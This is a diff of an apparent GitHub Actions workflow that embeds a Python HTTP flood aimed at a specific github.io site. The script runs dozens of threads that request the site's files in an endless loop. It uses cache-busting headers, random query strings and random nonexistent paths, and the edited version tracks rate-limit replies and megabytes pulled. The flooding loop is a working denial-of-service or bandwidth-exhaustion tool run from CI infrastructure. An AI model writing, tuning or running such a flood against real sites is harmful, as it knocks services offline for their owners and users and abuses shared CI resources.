@@ -19,19 +19,20 @@ jobs:
           import random, string, threading, requests
 
           BASE = "https://pronos-pollazos-tipster.github.io/PBCT/"
-          RUTAS = (["app.js"] * 4 + ["icono-512.png"] * 4 + ["icono.png"] * 3 +
-                   ["index.html"] * 2 + ["app.html"] * 2 + ["entrada.js"] * 2 +
-                   ["web.js"] * 2 + ["estilo.css"] + ["manifest.json"])
-          HILOS = 400
+          RUTAS = (["icono-512.png"] * 5 + ["app.js"] * 5 + ["icono.png"] * 4 +
+                   ["index.html"] * 2 + ["app.html"] * 2 + ["entrada.js"] * 2)
+          HILOS = 60
           n = [0]
-          malos = [0]
+          ok = [0]
+          fren = [0]
+          mb = [0.0]
           lock = threading.Lock()
 
           def currar():
               s = requests.Session()
               h = {"Cache-Control": "no-cache, no-store", "Pragma": "no-cache"}
               while True:
-                  if random.random() < 0.2:
+                  if random.random() < 0.1:
                       ruta = "x-" + "".join(random.choices(string.ascii_lowercase, k=7))
                   else:
                       ruta = random.choice(RUTAS)
@@ -40,10 +41,13 @@ jobs:
                       r = s.get(f"{BASE}{ruta}?v={b}", headers=h, timeout=15)
                       with lock:
                           n[0] += 1
-                          if r.status_code >= 500:
-                              malos[0] += 1
-                          if n[0] % 500 == 0:
-                              print(f"{n[0]} enviadas | {malos[0]} con 5xx | ultimo {r.status_code}", flush=True)
+                          if r.status_code == 200:
+                              ok[0] += 1
+                              mb[0] += len(r.content) / 1048576
+                          elif r.status_code == 429:
+                              fren[0] += 1
+                          if n[0] % 200 == 0:
+                              print(f"{n[0]} | ok {ok[0]} | 429 {fren[0]} | {mb[0]:.1f} MB", flush=True)
                   except Exception:
                       pass
 
